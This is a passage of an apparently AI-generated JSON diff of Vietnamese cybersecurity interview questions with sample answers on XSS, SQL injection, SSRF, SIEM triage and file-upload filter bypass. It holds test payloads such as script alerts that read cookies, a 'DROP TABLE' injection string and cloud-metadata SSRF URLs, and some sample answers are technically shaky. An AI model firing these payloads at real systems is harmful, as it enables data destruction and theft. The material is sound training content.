+   "explanation": "Câu hỏi đánh giá khả năng xác định và xử lý lỗ hổng OWASP Top 10 như Access Control, Information Disclosure. Trình bày đúng cách kiểm tra bảo mật và kiểm soát truy cập là yếu tố nền tảng cần có trong một Fresher.",
+   "keyPoints": [
+    "Kiểm tra access control",
+    "Xác minh authentication & authorization",
+    "Phân tích response để phát hiện thông tin nhạy cảm",
+    "Log analysis và phát hiện hành vi bất thường",
+    "Kiến thức cơ bản OWASP Top 10"
+   ],
+   "commonMistakes": [
+    "Không kiểm tra lại tính xác thực của endpoint",
+    "Bỏ qua việc phân tích log để tìm dấu hiệu xâm nhập",
+    "Chỉ tập trung vào response không kiểm tra token hoặc session"
+   ],
+   "followups": [
+    "Bạn sẽ làm gì nếu endpoint đó là một API endpoint không xác thực nhưng cần thiết phải có?",
+    "Làm thế nào để bạn cấu hình lại hệ thống để ngăn chặn trường hợp này?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-sc-79",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "XSS và Phân tích Web Application",
+   "tags": [
+    "XSS",
+    "web app",
+    "security analysis",
+    "input validation"
+   ],
+   "question": "Bạn phát hiện trên một trang chủ có phần hiển thị tên người dùng từ request parameter: `http://example.com/user?name=John`. Trong khi đó, không có bất kỳ xử lý nào cho dữ liệu đầu vào. Bạn sẽ làm gì để kiểm tra xem ứng dụng có bị lộ hổng XSS hay không?",
+   "sampleAnswer": "Sử dụng Burp Suite hoặc browser dev tools để gửi một payload như `<script>alert(1)</script>` trong parameter name và quan sát xem có hiện cảnh báo hoặc không. Nếu có, ứng dụng bị vulnerable với XSS reflected. Sau đó kiểm tra các phần khác của hệ thống cũng nhận input từ người dùng mà không validate hay escape.",
+   "explanation": "Phát triển kỹ năng kiểm tra XSS bằng cách sử dụng các công cụ như Burp Suite và hiểu rõ ảnh hưởng của đầu vào thô trong web application. Đây là kỹ năng cốt lõi trong quá trình phân tích bảo mật ứng dụng Web cho Fresher.",
+   "keyPoints": [
+    "Kiểm tra parameter input",
+    "Kiểm tra phản hồi có chứa script",
+    "Phân tích các endpoint nhận đầu vào từ người dùng",
+    "Sử dụng Burp Suite hoặc dev tools để kiểm tra",
+    "Hiểu rõ XSS reflected và cách phòng chống"
+   ],
+   "commonMistakes": [
+    "Bỏ qua việc kiểm tra parameter trong URL",
+    "Chỉ test với payload đơn giản mà không kiểm tra escape đầu vào",
+    "Không xác định rõ loại XSS tồn tại"
+   ],
+   "followups": [
+    "Làm thế nào để bạn đảm bảo rằng tất cả các endpoint đều được kiểm tra?",
+    "Có cách nào để tự động hóa quá trình kiểm tra XSS không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-sc-80",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "SIEM & Log Analysis in SOC",
+   "tags": [
+    "SIEM",
+    "log analysis",
+    "SOC",
+    "incident response"
+   ],
+   "question": "Trong một hệ thống SIEM của công ty, bạn nhận được cảnh báo từ firewall về lượng lớn các request GET tới một endpoint `/download/config` với IP nguồn là 10.10.10.5. Không có bất kỳ hành vi nào khác liên quan đến IP này trong log. Bạn sẽ xử lý tình huống này ra sao?",
+   "sampleAnswer": "Đầu tiên, phân tích thêm chi tiết request để xác định xem có các header hoặc parameter nào đặc biệt hay không. Sau đó, kiểm tra các log từ ứng dụng web và firewall để tìm mối liên hệ giữa IP và endpoint đó. Nếu thấy không có hành vi hợp lệ, nên dừng traffic từ IP này và tiến hành phân tích sâu hơn hoặc report cho team SOC để điều tra.",
+   "explanation": "Đánh giá khả năng xử lý sự cố trong môi trường SIEM. Người phỏng vấn muốn kiểm tra cách bạn tiếp cận cảnh báo, phân tích log và đưa ra hành động đúng đắn khi không có bất kỳ thông tin rõ ràng nào.",
+   "keyPoints": [
+    "Phân tích thêm request payload và headers",
+    "Kiểm tra logs từ nhiều nguồn",
+    "Xác định hành vi an toàn hay nguy hiểm",
+    "Đưa ra hành động ngăn chặn khi cần thiết",
+    "Tương tác với SOC hoặc team bảo mật khác"
+   ],
+   "commonMistakes": [
+    "Bỏ qua việc phân tích thêm request",
+    "Chỉ dừng IP mà không kiểm tra nguyên nhân",
+    "Không ghi nhận và báo cáo hành vi nguy hiểm"
+   ],
+   "followups": [
+    "Bạn có thể tự động hóa quá trình này trong SIEM không?",
+    "Bạn sẽ điều chỉnh thông số cảnh báo nếu thấy các request hợp lệ từ IP đó?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-sc-81",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "SSRF và Cloud Environment",
+   "tags": [
+    "SSRF",
+    "cloud",
+    "network security",
+    "endpoint"
+   ],
+   "question": "Bạn đang phân tích một service có endpoint `/api/image?src=http://cdn.example.com/image.jpg` để fetch ảnh từ URL truyền vào. Bạn nhận thấy rằng khi gửi payload `http://169.254.169.254/latest/meta-data/`, không có phản hồi gì từ hệ thống. Điều này cho bạn biết điều gì về ứng dụng?",
+   "sampleAnswer": "Điều này thể hiện ứng dụng có thể bị SSRF nhưng hệ thống không cho phép truy cập vào internal IP. Có thể đã có WAF hoặc firewall chặn các request đến 169.254.169.254. Tuy nhiên, cần kiểm tra xem nếu endpoint hỗ trợ file upload hay chuyển đổi URL sang local path có thể bị lợi dụng không.",
+   "explanation": "Câu hỏi kiểm tra hiểu biết của bạn về SSRF và môi trường cloud. Cần phân tích đúng dấu hiệu lỗ hổng và nhận định được hành vi hệ thống để đánh giá mức độ rủi ro.",
+   "keyPoints": [
+    "Hiểu về internal IP address của AWS (169.254.169.254)",
+    "Phân tích endpoint có bị SSRF không",
+    "Kiểm tra sự tồn tại của WAF hoặc firewall",
+    "Xác định hành vi của ứng dụng với URL input",
+    "Đánh giá mức độ nguy hiểm khi gặp SSRF"
+   ],
+   "commonMistakes": [
+    "Chỉ dựa vào phản hồi để kết luận",
+    "Không nhận diện được dấu hiệu SSRF",
+    "Bỏ qua cách hệ thống kiểm soát network request"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra thêm gì nếu nhận thấy ứng dụng có thể chuyển đổi URL sang local file?",
+    "Cấu hình nào nên được áp dụng để ngăn chặn SSRF?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-sc-82",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "Linux Security & File Analysis",
+   "tags": [
+    "Linux",
+    "file analysis",
+    "security",
+    "malware"
+   ],
+   "question": "Trong thư mục `/tmp`, bạn phát hiện file có tên `backup.sh`. Không có ứng dụng nào đang chạy trong hệ thống sử dụng nó. Bạn sẽ làm gì để phân tích file này?",
+   "sampleAnswer": "Đầu tiên, kiểm tra file bằng cách chạy lệnh `file backup.sh` hoặc `ls -l` để xác định loại file và quyền truy cập. Sau đó, đọc nội dung script xem có chứa đoạn mã độc hay không. Nếu nghi ngờ có hành vi nguy hiểm, nên sao lưu và phân tích trong môi trường sandbox.",
+   "explanation": "Kiểm tra hiểu biết về cách phân tích file trong Linux và nhận diện các yếu tố rủi ro từ các file bất thường, đặc biệt nếu không thuộc ứng dụng nào đang chạy.",
+   "keyPoints": [
+    "Sử dụng lệnh `file` hoặc `ls -l` để phân tích",
+    "Đọc nội dung file bằng editor hoặc `cat`/`less`",
+    "Phân tích script để xác định hành vi có nguy hiểm hay không",
+    "Đưa ra hành động an toàn như sandbox hoặc backup",
+    "Kiến thức cơ bản Linux security"
+   ],
+   "commonMistakes": [
+    "Chạy file trực tiếp mà không kiểm tra nội dung",
+    "Bỏ qua phân tích permission",
+    "Không sử dụng môi trường an toàn để phân tích"
+   ],
+   "followups": [
+    "Nếu bạn nhận thấy có hành vi network request trong file, bạn sẽ xử lý như thế nào?",
+    "Bạn sẽ làm gì nếu file đó là phần của một hệ thống quản lý bản sao?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-sc-83",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "Burp Suite & Network Security Testing",
+   "tags": [
+    "Burp Suite",
+    "network testing",
+    "security tool",
+    "pentesting"
+   ],
+   "question": "Bạn đang sử dụng Burp Suite để kiểm tra một ứng dụng web có chứa một endpoint `/user/upload` cho phép upload file. Bạn phát hiện rằng khi gửi một file `test.php` với payload `<phpinfo(); ?>`, file lại bị reject vì extension không hợp lệ. Bạn sẽ thử phương pháp nào để bypass filter?",
+   "sampleAnswer": "Thử dùng các kỹ thuật như thay đổi phần mở rộng như `.php.jpg`, hoặc dùng file có nội dung PHP trong image (image steganography), hoặc thử inject payload vào header của request. Ngoài ra, có thể dùng kỹ thuật upload và rename (upload với tên .jpg, sau đó điều hướng đến địa chỉ ảnh đó để chạy script).",
+   "explanation": "Đánh giá khả năng hiểu kỹ thuật bypass filter và kiểm tra bảo mật tại tầng network trong Burp Suite. Phù hợp với trình độ fresher có kiến thức về file upload漏洞.",
+   "keyPoints": [
+    "Hiểu về các kỹ thuật bypass extension filter",
+    "Biết cách sử dụng Burp Suite để thay đổi request",
+    "Sử dụng các kỹ thuật như image steganography",
+    "Kiến thức về file upload vulnerability",
+    "Tăng cường khả năng điều hướng URL để chạy script"
+   ],
+   "commonMistakes": [
+    "Không thử các extension khác nhau",
+    "Chỉ dùng kỹ thuật đơn giản mà không nghiên cứu sâu hơn",
+    "Bỏ qua kiểm tra header hoặc MIME type trong request"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra thêm phần nào để đảm bảo file không bị xử lý như một script?",
+    "Nếu bạn có thể thực hiện việc upload thành công, bạn sẽ kiểm tra xem nó có thực thi được command hay không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-te-84",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "technical",
+   "topic": "OWASP Top 10 và ứng dụng thực tế",
+   "tags": [
+    "owasp",
+    "vulnerability",
+    "web application",
+    "security"
+   ],
+   "question": "Một ứng dụng web bạn đang kiểm tra có chứa endpoint `/api/v1/user/profile` cho phép chỉnh sửa thông tin người dùng. Trong quá trình test, bạn nhận thấy hệ thống không kiểm tra định dạng của các trường dữ liệu đầu vào – ví dụ như trường email có thể nhận giá trị như `123456` hoặc `user@`. Bạn đánh giá rủi ro này thuộc OWASP Top 10 nào và cách khắc phục hiệu quả nhất là gì?",
+   "sampleAnswer": "Rủi ro này thuộc OWASP A03: Injection. Việc không kiểm tra định dạng đầu vào khiến ứng dụng dễ bị các cuộc tấn công như SQLi hoặc command injection nếu backend xử lý thông tin theo kiểu không an toàn. Cách khắc phục tốt nhất là thực hiện input validation chặt chẽ, sử dụng whitelist cho từng trường và áp dụng parameterized queries nếu có liên quan đến DB.",
+   "explanation": "Câu hỏi kiểm tra khả năng phân tích rủi ro dựa trên OWASP Top 10 và hiểu biết về các kỹ thuật kiểm soát đầu vào. Nhà tuyển dụng đánh giá được sự hiểu biết thực tế và khả năng tư duy logic trong xử lý lỗ hổng.",
+   "keyPoints": [
+    "Hiểu rõ OWASP Top 10 và các hạng mục",
+    "Phân tích mối liên hệ giữa lỗi kỹ thuật và yếu tố bảo mật",
+    "Biết cách phòng chống injection tại tầng ứng dụng"
+   ],
+   "commonMistakes": [
+    "Không phân loại đúng loại lỗi bảo mật (ví dụ nhầm lẫn với XSS)",
+    "Đưa ra giải pháp không phù hợp với ngữ cảnh thực tế"
+   ],
+   "followups": [
+    "Bạn có thể mô tả một ví dụ cụ thể về việc kiểm tra input validation trong hệ thống?",
+    "Khi phát hiện lỗi injection, bạn sẽ kiểm tra các trường nào để đảm bảo toàn diện hơn?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-te-85",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "technical",
+   "topic": "SQL Injection cơ bản",
+   "tags": [
+    "sql injection",
+    "database",
+    "security",
+    "pentest"
+   ],
+   "question": "Trong một ứng dụng bạn đang kiểm tra, endpoint `/search` nhận tham số query để tìm kiếm sản phẩm. Bạn thử nhập vào tham số: `'; DROP TABLE products; --`. Nếu hệ thống không có biện pháp xử lý input nào, hãy mô tả các bước bạn sẽ thực hiện để kiểm tra xem có thể bị SQL Injection hay không?",
+   "sampleAnswer": "Tôi sẽ gửi request với tham số `query='; DROP TABLE products; --` và quan sát phản hồi. Nếu hệ thống trả về lỗi SQL hoặc bảng products bị xóa, thì hệ thống khả năng bị SQLi. Ngoài ra, nếu có một phần response chứa dữ liệu từ DB như tên sản phẩm vẫn hiển thị đúng thì có thể là SQLi không trực tiếp làm crash mà chỉ trích xuất.",
+   "explanation": "Câu hỏi kiểm tra kỹ năng phân tích và xác định lỗ hổng SQLi trong môi trường thực tế, đặc biệt khi input đầu vào chưa được kiểm soát. Nhà tuyển dụng đánh giá khả năng thực hành và tư duy logic khi phỏng đoán các hành vi của hệ thống.",
+   "keyPoints": [
+    "Biết cách xây dựng payload SQLi đơn giản",
+    "Hiểu phản hồi lỗi DB để xác định lỗ hổng",
+    "Có kỹ năng quan sát và phân tích phản hồi ứng dụng"
+   ],
+   "commonMistakes": [
+    "Chỉ kiểm tra bằng cách nhập payload mà không phân tích phản hồi",
+    "Không nhận diện được dấu hiệu của SQLi ở level logic"
+   ],
+   "followups": [
+    "Bạn có thể giải thích các kỹ thuật bypass cơ bản trong SQLi?",
+    "Khi hệ thống có WAF, bạn sẽ xử lý như thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-te-86",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "technical",
+   "topic": "XSS và cách kiểm tra",
+   "tags": [
+    "xss",
+    "web security",
+    "input validation",
+    "browser"
+   ],
+   "question": "Trong một ứng dụng có endpoint `/comment` nhận nội dung bình luận từ người dùng, bạn thấy hệ thống không escape HTML trước khi hiển thị. Bạn thử gửi payload `<script>alert(1)</script>` và thấy script được thực thi trong trình duyệt. Hãy mô tả các bước bạn sẽ thực hiện để xác định xem lỗ hổng này là reflected XSS hay stored XSS?",
+   "sampleAnswer": "Tôi sẽ kiểm tra phản hồi từ server với cùng một payload, nếu chỉ xuất hiện khi request gửi lần đầu thì là reflected. Nếu nội dung payload được lưu trữ trong DB và hiển thị lại mỗi khi người dùng truy cập một trang nào đó, thì đó là stored. Lưu ý rằng XSS có thể bị chặn bởi CSP, nên cần kiểm tra header của response.",
+   "explanation": "Câu hỏi đánh giá khả năng phân tích loại lỗ hổng XSS dựa trên hành vi phản hồi hệ thống và hiểu biết về cách hoạt động của XSS ở các cấp độ khác nhau.",
+   "keyPoints": [
+    "Phân biệt reflected vs stored XSS",
+    "Kiểm tra phản hồi ứng dụng khi có payload đầu vào",
+    "Hiểu vai trò của CSP và header bảo mật"
+   ],
+   "commonMistakes": [
+    "Sai phân loại loại XSS",
+    "Bỏ qua kiểm tra header bảo mật khi đánh giá lỗ hổng"
+   ],
+   "followups": [
+    "Khi phát hiện một XSS, bạn sẽ kiểm tra các phương pháp khác để chặn hay không?",
+    "Bạn có thể dùng Burp Suite để phát hiện các trường hợp XSS thông qua việc intercept và thay đổi request?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-te-87",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "technical",
+   "topic": "SSRF cơ bản",
+   "tags": [
+    "ssrf",
+    "network security",
+    "web application",
+    "vulnerability"
+   ],
+   "question": "Một endpoint `/proxy` cho phép người dùng truyền URL để tải nội dung từ một nguồn bên ngoài. Khi thử với URL `http://169.254.169.254/latest/meta-data/`, bạn nhận được phản hồi trả về. Bạn sẽ xác định lỗ hổng này theo mô hình nào và làm thế nào để kiểm tra thêm?",
+   "sampleAnswer": "Đây là dấu hiệu của SSRF, vì endpoint cho phép request từ bên ngoài nhưng không kiểm soát địa chỉ đích. Tôi sẽ kiểm tra các địa chỉ nội bộ như 10.x.x.x hoặc 127.0.0.1 và xem response có chứa thông tin nhạy cảm nào hay không. Nếu có thể truy cập metadata của EC2, thì lỗ hổng này rất nguy hiểm.",
+   "explanation": "Câu hỏi kiểm tra mức độ hiểu biết về SSRF, đặc biệt là các địa chỉ mạng nội bộ có thể bị truy cập từ bên ngoài nếu không được kiểm soát.",
+   "keyPoints": [
+    "Biết cách xác định SSRF từ các địa chỉ mạng nội bộ",
+    "Hiểu vai trò của EC2 metadata service trong SSRF",
+    "Kiểm tra và xác minh sự tồn tại của lỗ hổng"
+   ],
+   "commonMistakes": [
+    "Không hiểu rõ địa chỉ IP nội bộ có thể bị truy cập từ bên ngoài",
+    "Bỏ qua việc kiểm tra các header và response để phát hiện SSRF"
+   ],
+   "followups": [
+    "Bạn có thể mô tả cấu trúc của một request SSRF điển hình không?",
+    "Làm thế nào để ngăn chặn SSRF tại tầng ứng dụng?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-te-88",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "technical",
+   "topic": "SIEM và SOC hoạt động",
+   "tags": [
+    "siem",
+    "soc",
+    "log management",
+    "security operations"
+   ],
+   "question": "Trong một hệ thống SIEM bạn đang giám sát, bạn nhận thấy có hàng trăm alert liên quan đến request đến endpoint `http://169.254.169.254` từ một IP cố định. Các cảnh báo này không được xác minh là hành vi độc hại. Bạn sẽ thực hiện bước nào tiếp theo để phân tích và xử lý?",
+   "sampleAnswer": "Tôi sẽ tiến hành phân tích log chi tiết hơn, xem xét các request có chứa payload, địa chỉ IP nguồn, thời điểm bị phát hiện. Sau đó, tôi sẽ xác minh xem có thể xảy ra SSRF không, hoặc kiểm tra nếu đây là cảnh báo false positive. Nếu là lỗ hổng thực sự, tôi sẽ gửi report cho team bảo mật để xử lý.",
+   "explanation": "Câu hỏi đánh giá kỹ năng phân tích cảnh báo và xử lý tình huống trong môi trường SOC.",
+   "keyPoints": [
+    "Có khả năng xử lý cảnh báo từ SIEM",
+    "Biết cách loại bỏ false positive",
+    "Kỹ năng phân tích log và điều tra sự cố"
+   ],
+   "commonMistakes": [
+    "Chấp nhận tất cả alert mà không phân tích kỹ",
+    "Không có kế hoạch hành động sau khi phát hiện cảnh báo"
+   ],
+   "followups": [
+    "Bạn sẽ xử lý alert đó trong thời gian ngắn là bao lâu?",
+    "Có thể nào dùng playbook để trả lời các cảnh báo này không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-te-89",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "technical",
+   "topic": "Linux security và kiểm tra log",
+   "tags": [
+    "linux",
+    "security audit",
+    "shell access",
+    "system monitoring"
+   ],
+   "question": "Trong thư mục `/tmp` bạn phát hiện một file tên là `backup.sh`. File này không thuộc về bất kỳ ứng dụng nào đang chạy. Bạn sẽ thực hiện bước gì để xác định xem file này có nguy hiểm hay không?",
+   "sampleAnswer": "Tôi sẽ kiểm tra nội dung file bằng lệnh `cat backup.sh`, kiểm tra quyền truy cập, xem ai sở hữu file (`ls -l /tmp/backup.sh`) và nếu thấy nó chạy với quyền root hoặc người dùng có quyền cao, tôi sẽ tiến hành phân tích logic của script hoặc xem xét file này có bị tấn công hay không.",
+   "explanation": "Câu hỏi đánh giá khả năng phân tích rủi ro trong môi trường Linux, từ việc kiểm tra file đến suy đoán về hành vi của hệ thống.",
+   "keyPoints": [
+    "Biết cách kiểm tra quyền truy cập và owner của file",
+    "Kiểm tra nội dung script có nguy cơ hay không",
+    "Hiểu vai trò của thư mục tmp trong bảo mật hệ thống"
+   ],
+   "commonMistakes": [
+    "Bỏ qua việc kiểm tra quyền sở hữu và nội dung file",
+    "Không đánh giá hành vi của file trong môi trường thực tế"
+   ],
+   "followups": [
+    "Nếu bạn phát hiện file shell script trên một hệ thống production, bạn sẽ xử lý như thế nào?",
+    "Bạn có thể kiểm tra log để xem file đó có được executed không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-sc-90",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "scenario",
+   "topic": "SQL Injection trong API có xác thực token",
+   "tags": [
+    "OWASP",
+    "SQL Injection",
+    "API"
+   ],
+   "question": "Bạn đang kiểm tra một endpoint API `/api/v1/user/update` với phương pháp kiểm tra SQL Injection. Endpoint yêu cầu header `Authorization: Bearer <token>` để xác thực người dùng. Bạn nhận thấy token không được kiểm tra đúng cách trong query DB, dẫn đến có thể bị chèn SQL. Bạn sẽ làm gì để kiểm tra xem vulnerability này có tồn tại không?",
+   "sampleAnswer": "Đầu tiên, tôi sẽ inject payload với dấu single quote (') vào một field đầu vào của request để xem hệ thống trả về lỗi hay không. Nếu trả về lỗi, tôi sẽ tiến hành thử các payload như `1' OR '1'='1` để kiểm tra nếu có thể truy cập dữ liệu không mong muốn. Tiếp theo, tôi sẽ xác định xem token được truyền vào có bị bypass trong phần query hay không – ví dụ với SQLi dùng parameter binding, tôi sẽ cố gắng chèn thêm logic điều kiện để lấy dữ liệu từ DB khác. Nếu kết quả cho thấy hệ thống không xử lý hợp lệ, mình sẽ báo cáo chi tiết với các bước xác minh và đề xuất fix bằng cách dùng prepared statement hoặc parameterized query.",
+   "explanation": "Câu hỏi kiểm tra khả năng nhận diện và phân tích lỗ hổng SQL Injection trong môi trường có xác thực token. Nhà tuyển dụng muốn đánh giá tư duy logic, kỹ năng xác minh lỗi và cách xử lý khi có quyền truy cập bị lỗ hổng.",
+   "keyPoints": [
+    "Xác định được điểm yếu trong xử lý đầu vào",
+    "Kiểm tra sự tồn tại của SQL Injection qua lỗi hệ thống hoặc response",
+    "Hiểu được cách xác thực token ảnh hưởng tới việc kiểm tra vulnerability",
+    "Biết sử dụng kỹ thuật inject payload chuẩn xác"
+   ],
+   "commonMistakes": [
+    "Chỉ kiểm tra bằng cách inject đơn giản mà không xác minh thông tin có bị lộ hay không",
+    "Bỏ qua việc xem xét token trong query và nghĩ rằng mọi thứ đều an toàn nếu có auth header",
+    "Không thử các payload phức tạp để tránh bị filter"
+   ],
+   "followups": [
+    "Nếu bạn phát hiện SQLi nhưng không thể lấy được dữ liệu, bạn sẽ làm gì tiếp theo?",
+    "Bạn sẽ sử dụng công cụ nào để kiểm tra SQL Injection trong môi trường API có xác thực?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-sc-91",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "scenario",
+   "topic": "XSS trên endpoint cho phép upload file",
+   "tags": [
+    "XSS",
+    "file upload",
+    "Burp Suite"
+   ],
+   "question": "Bạn đang phân tích một endpoint `/upload` cho phép upload file với kiểm tra loại file. Bạn thấy file được upload không bị escape khi hiển thị lại, và bạn có thể upload một file .html chứa script. Bạn sẽ kiểm tra xem exploit này có hoạt động không bằng cách nào?",
+   "sampleAnswer": "Tôi sẽ kiểm tra trước tiên việc có bị filter không đối với extension .html hoặc có kiểm tra nội dung file để tránh upload script không. Sau đó, tôi sẽ upload một file HTML đơn giản chứa `<script>alert(document.cookie)</script>` và thử truy cập đường dẫn của file đã upload để xem nếu có kích hoạt được XSS không. Nếu có thể load file lên và script chạy thì sẽ xác định được rằng hệ thống bị vulnerable với XSS khi hiển thị nội dung file upload, đặc biệt là nếu không escape đúng các tag HTML.",
+   "explanation": "Đánh giá khả năng nhận diện lỗ hổng XSS trong trường hợp có phần upload file, cũng như kiểm tra kỹ thuật kiểm tra thực tế và phân tích hành vi của hệ thống khi xử lý file.",
+   "keyPoints": [
+    "Phân tích kỹ lưỡng file upload",
+    "Kiểm tra đầu ra không bị escape đúng cách",
+    "Xác định được cách khai thác XSS từ file có thể chứa script",
+    "Sử dụng Burp Suite để xem và chỉnh sửa request"
+   ],
+   "commonMistakes": [
+    "Chỉ quan tâm đến kiểu file mà chưa kiểm tra nội dung của file sau upload",
+    "Bỏ qua việc kiểm tra xem hệ thống có escape HTML không khi hiển thị file upload",
+    "Không kiểm tra xem file có thể được lưu ở đâu để truy cập được"
+   ],
+   "followups": [
+    "Nếu bạn phát hiện endpoint upload cho phép upload file nhưng không có filter, bạn sẽ đề xuất cách xử lý?",
+    "Bạn sẽ làm gì nếu có thể upload được file và chạy JS tại địa chỉ này?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-sc-92",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "scenario",
+   "topic": "SSRF khi xử lý request từ user",
+   "tags": [
+    "SSRF",
+    "OWASP",
+    "API"
+   ],
+   "question": "Bạn đang kiểm tra endpoint `/proxy` của một hệ thống API cho phép người dùng truyền vào URL và lấy nội dung trả về từ URL đó. Bạn nhận thấy rằng không có filter nào đối với input URL, nên nếu người dùng gửi `http://127.0.0.1:8080/api/internal` thì có thể bị SSRF. Bạn sẽ thử kiểm tra tính vulnerable của endpoint này ra sao?",
+   "sampleAnswer": "Tôi sẽ bắt đầu với việc thử inject các URL như `http://localhost`, `http://127.0.0.1`, hoặc với cổng nội bộ để xem hệ thống có phản hồi gì. Nếu nhận được response từ các địa chỉ nội bộ, thì có thể xác định được điểm yếu SSRF. Tôi sẽ cũng test thêm với các endpoint như `http://169.254.169.254/latest/meta-data/` (AWS instance metadata) để thử xem hệ thống có bị truy cập vào internal service không. Nếu thấy trả về thông tin, có thể khai thác được quyền truy cập nội bộ.",
+   "explanation": "Đánh giá việc nhận diện và kiểm tra lỗ hổng SSRF trong môi trường API, cũng như hiểu biết về cách các hệ thống có thể bị lợi dụng từ bên trong mạng nội bộ.",
+   "keyPoints": [
+    "Nhận diện URL input không bị filter",
+    "Kiểm thử các endpoint nội bộ như `localhost`, `127.0.0.1`",
+    "Biết cách kiểm tra SSRF qua response từ internal service",
+    "Hiểu được mối nguy của việc cho phép truy cập mạng nội bộ"
+   ],
+   "commonMistakes": [
+    "Chỉ thử những URL đơn giản mà không kiểm tra các hệ thống nội bộ có thể bị truy cập",
+    "Không xem xét response hoặc log khi inject SSRF để xác định đúng lỗ hổng",
+    "Bỏ qua việc kiểm tra các cổng hay service nội bộ"
+   ],
+   "followups": [
+    "Bạn sẽ xử lý khi phát hiện SSRF trong một API thực tế?",
+    "Làm thế nào để ngăn chặn SSRF trong hệ thống API?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-sc-93",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "scenario",
+   "topic": "SIEM cảnh báo nhiều login failed từ IP duy nhất",
+   "tags": [
+    "SIEM",
+    "SOC",
+    "Brute Force"
+   ],
+   "question": "Trong một môi trường SIEM, bạn nhận thấy hàng loạt alert `login attempt failed` đến từ một địa chỉ IP duy nhất. Bạn sẽ xử lý tình huống này như thế nào?",
+   "sampleAnswer": "Đầu tiên, tôi sẽ xác minh xem địa chỉ IP này có nằm trong danh sách đáng ngờ không – kiểm tra nếu IP đó có phải là của người dùng hợp lệ hay không. Sau đó, tôi sẽ kiểm tra thời gian và tần suất các request để đánh giá xem có khả năng bị brute-force không. Nếu có dấu hiệu tấn công, tôi sẽ cảnh báo nhóm bảo mật hoặc chặn địa chỉ trong firewall. Tôi cũng sẽ log lại và phân tích thêm về các credential được sử dụng để xem có pattern nào không.",
+   "explanation": "Kiểm tra kỹ năng xử lý tình huống thực tế trong SOC, cách phân tích log để phát hiện tấn công brute-force, cũng như khả năng phản hồi và báo cáo.",
+   "keyPoints": [
+    "Phân tích log và xác định mức độ nguy hiểm",
+    "Nhận diện các dấu hiệu tấn công brute-force",
+    "Biết cách phản hồi: cảnh báo hoặc block IP",
+    "Hiểu vai trò của SIEM trong SOC"
+   ],
+   "commonMistakes": [
+    "Chỉ thấy log mà không phân tích thêm",
+    "Không xác định được IP có đáng ngờ hay không",
+    "Bỏ qua các bước cảnh báo hoặc hành động phản hồi sau khi phát hiện"
+   ],
+   "followups": [
+    "Bạn có thể nói rõ cách bạn sẽ cấu hình rule trong SIEM để tự động cảnh báo khi có nhiều login fail?",
+    "Trong trường hợp IP đó là của một máy chủ hợp lệ, bạn sẽ làm gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-junior-sc-94",
+   "track": "cyber",
+   "level": "Junior",
+   "kind": "scenario",
+   "topic": "XSS qua parameter truyền vào tên người dùng",
+   "tags": [
+    "XSS",
+    "OWASP",
+    "parameter"
+   ],
+   "question": "Bạn phát hiện trên trang chủ có endpoint `/user?name=John` hiển thị thông tin tên người dùng. Người dùng nhập `John<script>alert(1)</script>` thì hệ thống không escape HTML. Bạn sẽ kiểm tra xem có thể khai thác được XSS không?",
+   "sampleAnswer": "Tôi sẽ truyền vào URL một payload script như `<script>alert(1)</script>`, sau đó truy cập link để xem nếu JavaScript có chạy không. Nếu có thể, thì hệ thống bị vulnerable với XSS. Tôi cũng có thể try payload phức tạp hơn như `onload=alert(1)` nếu hệ thống không escape HTML đúng cách. Ngoài ra, nếu hệ thống hiển thị tên người dùng ở nhiều nơi khác nhau, tôi sẽ kiểm tra xem tất cả đều có bị ảnh hưởng hay không.",
+   "explanation": "Kiểm tra kỹ năng nhận diện lỗ hổng XSS trong parameter URL và khả năng phân tích input để khai thác lỗi.",
+   "keyPoints": [
+    "Phát hiện đầu vào không escape HTML",
+    "Thử payload đơn giản để kiểm tra XSS",
+    "Kiểm tra các vị trí khác có bị ảnh hưởng không khi xem thông tin người dùng",
+    "Hiểu được cách JavaScript có thể chạy nếu không escape"
+   ],
+   "commonMistakes": [
+    "Chỉ thử một payload đơn giản mà không kiểm tra nhiều trường hợp",
